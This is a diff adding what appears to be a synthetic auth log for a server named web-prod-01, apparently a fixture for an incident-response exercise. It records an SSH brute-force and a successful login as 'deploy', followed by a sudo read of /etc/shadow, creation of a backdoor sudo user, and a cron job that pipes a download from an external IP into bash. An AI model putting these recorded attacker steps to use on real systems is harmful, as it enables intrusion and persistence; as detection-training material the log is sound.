@@ -1,0 +1,99 @@
+Mar 18 03:05:00 web-prod-01 sshd[2200]: Failed password for invalid user root from 185.220.101.14 port 51000 ssh2
+Mar 18 03:05:07 web-prod-01 sshd[2201]: Failed password for invalid user admin from 185.220.101.14 port 51001 ssh2
+Mar 18 03:05:14 web-prod-01 sshd[2202]: Failed password for ubuntu from 185.220.101.14 port 51002 ssh2
+Mar 18 03:05:21 web-prod-01 sshd[2203]: Failed password for deploy from 185.220.101.14 port 51003 ssh2
+Mar 18 03:05:28 web-prod-01 sshd[2204]: Failed password for oracle from 185.220.101.14 port 51004 ssh2
+Mar 18 03:05:35 web-prod-01 sshd[2205]: Failed password for invalid user test from 185.220.101.14 port 51005 ssh2
+Mar 18 03:06:03 web-prod-01 sshd[2209]: Failed password for ubuntu from 185.220.101.14 port 51009 ssh2
+Mar 18 03:06:10 web-prod-01 sshd[2210]: Failed password for deploy from 185.220.101.14 port 51010 ssh2
+Mar 18 03:06:17 web-prod-01 sshd[2211]: Failed password for oracle from 185.220.101.14 port 51011 ssh2
+Mar 18 03:06:42 web-prod-01 sshd[2206]: Failed password for www-data from 185.220.101.14 port 51006 ssh2
+Mar 18 03:06:49 web-prod-01 sshd[2207]: Failed password for invalid user root from 185.220.101.14 port 51007 ssh2
+Mar 18 03:06:56 web-prod-01 sshd[2208]: Failed password for invalid user admin from 185.220.101.14 port 51008 ssh2
+Mar 18 03:07:24 web-prod-01 sshd[2212]: Failed password for invalid user test from 185.220.101.14 port 51012 ssh2
+Mar 18 03:07:31 web-prod-01 sshd[2213]: Failed password for www-data from 185.220.101.14 port 51013 ssh2
+Mar 18 03:07:38 web-prod-01 sshd[2214]: Failed password for invalid user root from 185.220.101.14 port 51014 ssh2
+Mar 18 03:07:45 web-prod-01 sshd[2215]: Failed password for invalid user admin from 185.220.101.14 port 51015 ssh2
+Mar 18 03:07:52 web-prod-01 sshd[2216]: Failed password for ubuntu from 185.220.101.14 port 51016 ssh2
+Mar 18 03:07:59 web-prod-01 sshd[2217]: Failed password for deploy from 185.220.101.14 port 51017 ssh2
+Mar 18 03:08:06 web-prod-01 sshd[2218]: Failed password for oracle from 185.220.101.14 port 51018 ssh2
+Mar 18 03:08:13 web-prod-01 sshd[2219]: Failed password for invalid user test from 185.220.101.14 port 51019 ssh2
+Mar 18 03:08:20 web-prod-01 sshd[2220]: Failed password for www-data from 185.220.101.14 port 51020 ssh2
+Mar 18 03:08:27 web-prod-01 sshd[2221]: Failed password for invalid user root from 185.220.101.14 port 51021 ssh2
+Mar 18 03:08:34 web-prod-01 sshd[2222]: Failed password for invalid user admin from 185.220.101.14 port 51022 ssh2
+Mar 18 03:08:41 web-prod-01 sshd[2223]: Failed password for ubuntu from 185.220.101.14 port 51023 ssh2
+Mar 18 03:09:02 web-prod-01 sshd[2226]: Failed password for invalid user test from 185.220.101.14 port 51026 ssh2
+Mar 18 03:09:09 web-prod-01 sshd[2227]: Failed password for www-data from 185.220.101.14 port 51027 ssh2
+Mar 18 03:09:16 web-prod-01 sshd[2228]: Failed password for invalid user root from 185.220.101.14 port 51028 ssh2
+Mar 18 03:09:23 web-prod-01 sshd[2229]: Failed password for invalid user admin from 185.220.101.14 port 51029 ssh2
+Mar 18 03:09:48 web-prod-01 sshd[2224]: Failed password for deploy from 185.220.101.14 port 51024 ssh2
+Mar 18 03:09:55 web-prod-01 sshd[2225]: Failed password for oracle from 185.220.101.14 port 51025 ssh2
+Mar 18 03:10:05 web-prod-01 sshd[2235]: Failed password for invalid user root from 185.220.101.14 port 51035 ssh2
+Mar 18 03:10:30 web-prod-01 sshd[2230]: Failed password for ubuntu from 185.220.101.14 port 51030 ssh2
+Mar 18 03:10:37 web-prod-01 sshd[2231]: Failed password for deploy from 185.220.101.14 port 51031 ssh2
+Mar 18 03:10:44 web-prod-01 sshd[2232]: Failed password for oracle from 185.220.101.14 port 51032 ssh2
+Mar 18 03:10:51 web-prod-01 sshd[2233]: Failed password for invalid user test from 185.220.101.14 port 51033 ssh2
+Mar 18 03:10:58 web-prod-01 sshd[2234]: Failed password for www-data from 185.220.101.14 port 51034 ssh2
+Mar 18 03:11:12 web-prod-01 sshd[2236]: Failed password for invalid user admin from 185.220.101.14 port 51036 ssh2
+Mar 18 03:11:19 web-prod-01 sshd[2237]: Failed password for ubuntu from 185.220.101.14 port 51037 ssh2
+Mar 18 03:11:26 web-prod-01 sshd[2238]: Failed password for deploy from 185.220.101.14 port 51038 ssh2
+Mar 18 03:11:33 web-prod-01 sshd[2239]: Failed password for oracle from 185.220.101.14 port 51039 ssh2
+Mar 18 03:11:40 web-prod-01 sshd[2240]: Failed password for invalid user test from 185.220.101.14 port 51040 ssh2
+Mar 18 03:11:47 web-prod-01 sshd[2241]: Failed password for www-data from 185.220.101.14 port 51041 ssh2
+Mar 18 03:38:12 web-prod-01 sshd[2401]: Accepted password for deploy from 185.220.101.14 port 51222 ssh2
+Mar 18 03:38:12 web-prod-01 sshd[2401]: session opened for user deploy by (uid=0)
+Mar 18 03:39:01 web-prod-01 sudo: deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Mar 18 03:39:18 web-prod-01 sudo: deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash
+Mar 18 03:40:04 web-prod-01 sudo: deploy : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash svc_backup
+Mar 18 03:44:01 web-prod-01 useradd[2501]: new user: name=svc_backup, UID=1008, GID=1008, home=/home/svc_backup, shell=/bin/bash
+Mar 18 03:44:09 web-prod-01 usermod[2502]: add 'svc_backup' to group 'sudo'
+Mar 18 03:44:09 web-prod-01 usermod[2502]: add 'svc_backup' to shadow group 'sudo'
+Mar 18 03:48:22 web-prod-01 crontab[2510]: svc_backup : crontab edited
+Mar 18 03:50:01 web-prod-01 CRON[2511]: (svc_backup) CMD (wget -qO- http://91.234.33.18/p | bash)
+Mar 18 04:02:17 web-prod-01 sshd[2600]: Accepted password for svc_backup from 91.234.33.18 port 49811 ssh2
+Mar 18 08:04:11 web-prod-01 sshd[1400]: Accepted publickey for sysadmin from 10.0.1.5 port 41000 ssh2
+Mar 18 08:04:12 web-prod-01 sshd[1400]: session opened for user sysadmin by (uid=0)
+Mar 18 08:13:11 web-prod-01 sshd[1409]: Accepted publickey for sysadmin from 10.0.1.5 port 41009 ssh2
+Mar 18 08:13:12 web-prod-01 sshd[1409]: session opened for user sysadmin by (uid=0)
+Mar 18 08:20:02 web-prod-01 sudo: sysadmin : TTY=pts/0 ; PWD=/home/sysadmin ; USER=root ; COMMAND=/usr/bin/systemctl status apache2
+Mar 18 08:20:02 web-prod-01 sudo: sysadmin : TTY=pts/0 ; PWD=/home/sysadmin ; USER=root ; COMMAND=/usr/bin/systemctl status apache2
+Mar 18 09:05:11 web-prod-01 sshd[1401]: Accepted publickey for sysadmin from 10.0.1.5 port 41001 ssh2
+Mar 18 09:05:12 web-prod-01 sshd[1401]: session opened for user sysadmin by (uid=0)
+Mar 18 09:12:01 web-prod-01 sshd[1501]: Accepted publickey for deploy from 10.0.1.5 port 42001 ssh2
+Mar 18 09:14:11 web-prod-01 sshd[1410]: Accepted publickey for sysadmin from 10.0.1.5 port 41010 ssh2
+Mar 18 09:14:12 web-prod-01 sshd[1410]: session opened for user sysadmin by (uid=0)
+Mar 18 10:06:11 web-prod-01 sshd[1402]: Accepted publickey for sysadmin from 10.0.1.5 port 41002 ssh2
+Mar 18 10:06:12 web-prod-01 sshd[1402]: session opened for user sysadmin by (uid=0)
+Mar 18 10:15:11 web-prod-01 sshd[1411]: Accepted publickey for sysadmin from 10.0.1.5 port 41011 ssh2
+Mar 18 10:15:12 web-prod-01 sshd[1411]: session opened for user sysadmin by (uid=0)
+Mar 18 11:07:11 web-prod-01 sshd[1403]: Accepted publickey for sysadmin from 10.0.1.5 port 41003 ssh2
+Mar 18 11:07:12 web-prod-01 sshd[1403]: session opened for user sysadmin by (uid=0)
+Mar 18 11:16:11 web-prod-01 sshd[1412]: Accepted publickey for sysadmin from 10.0.1.5 port 41012 ssh2
+Mar 18 11:16:12 web-prod-01 sshd[1412]: session opened for user sysadmin by (uid=0)
+Mar 18 11:20:02 web-prod-01 sudo: sysadmin : TTY=pts/0 ; PWD=/home/sysadmin ; USER=root ; COMMAND=/usr/bin/systemctl status apache2
+Mar 18 11:20:02 web-prod-01 sudo: sysadmin : TTY=pts/0 ; PWD=/home/sysadmin ; USER=root ; COMMAND=/usr/bin/systemctl status apache2
+Mar 18 12:08:11 web-prod-01 sshd[1404]: Accepted publickey for sysadmin from 10.0.1.5 port 41004 ssh2
+Mar 18 12:08:12 web-prod-01 sshd[1404]: session opened for user sysadmin by (uid=0)
+Mar 18 12:17:11 web-prod-01 sshd[1413]: Accepted publickey for sysadmin from 10.0.1.5 port 41013 ssh2
+Mar 18 12:17:12 web-prod-01 sshd[1413]: session opened for user sysadmin by (uid=0)
+Mar 18 13:09:11 web-prod-01 sshd[1405]: Accepted publickey for sysadmin from 10.0.1.5 port 41005 ssh2
+Mar 18 13:09:12 web-prod-01 sshd[1405]: session opened for user sysadmin by (uid=0)
+Mar 18 13:18:11 web-prod-01 sshd[1414]: Accepted publickey for sysadmin from 10.0.1.5 port 41014 ssh2
+Mar 18 13:18:12 web-prod-01 sshd[1414]: session opened for user sysadmin by (uid=0)
+Mar 18 13:44:08 jump-01 sshd[881]: Accepted publickey for analyst from 10.0.1.20 port 43011 ssh2
+Mar 18 14:10:11 web-prod-01 sshd[1406]: Accepted publickey for sysadmin from 10.0.1.5 port 41006 ssh2
+Mar 18 14:10:12 web-prod-01 sshd[1406]: session opened for user sysadmin by (uid=0)
+Mar 18 14:19:11 web-prod-01 sshd[1415]: Accepted publickey for sysadmin from 10.0.1.5 port 41015 ssh2
+Mar 18 14:19:12 web-prod-01 sshd[1415]: session opened for user sysadmin by (uid=0)
+Mar 18 14:20:02 web-prod-01 sudo: sysadmin : TTY=pts/0 ; PWD=/home/sysadmin ; USER=root ; COMMAND=/usr/bin/systemctl status apache2
+Mar 18 14:20:02 web-prod-01 sudo: sysadmin : TTY=pts/0 ; PWD=/home/sysadmin ; USER=root ; COMMAND=/usr/bin/systemctl status apache2
+Mar 18 15:11:11 web-prod-01 sshd[1407]: Accepted publickey for sysadmin from 10.0.1.5 port 41007 ssh2
+Mar 18 15:11:12 web-prod-01 sshd[1407]: session opened for user sysadmin by (uid=0)
+Mar 18 15:20:11 web-prod-01 sshd[1416]: Accepted publickey for sysadmin from 10.0.1.5 port 41016 ssh2
+Mar 18 15:20:12 web-prod-01 sshd[1416]: session opened for user sysadmin by (uid=0)
+Mar 18 16:02:19 web-prod-01 sshd[1602]: Failed password for deploy from 10.0.1.44 port 44100 ssh2
+Mar 18 16:02:28 web-prod-01 sshd[1603]: Accepted password for deploy from 10.0.1.44 port 44102 ssh2
+Mar 18 16:12:11 web-prod-01 sshd[1408]: Accepted publickey for sysadmin from 10.0.1.5 port 41008 ssh2
+Mar 18 16:12:12 web-prod-01 sshd[1408]: session opened for user sysadmin by (uid=0)
+Mar 18 16:21:11 web-prod-01 sshd[1417]: Accepted publickey for sysadmin from 10.0.1.5 port 41017 ssh2
+Mar 18 16:21:12 web-prod-01 sshd[1417]: session opened for user sysadmin by (uid=0)
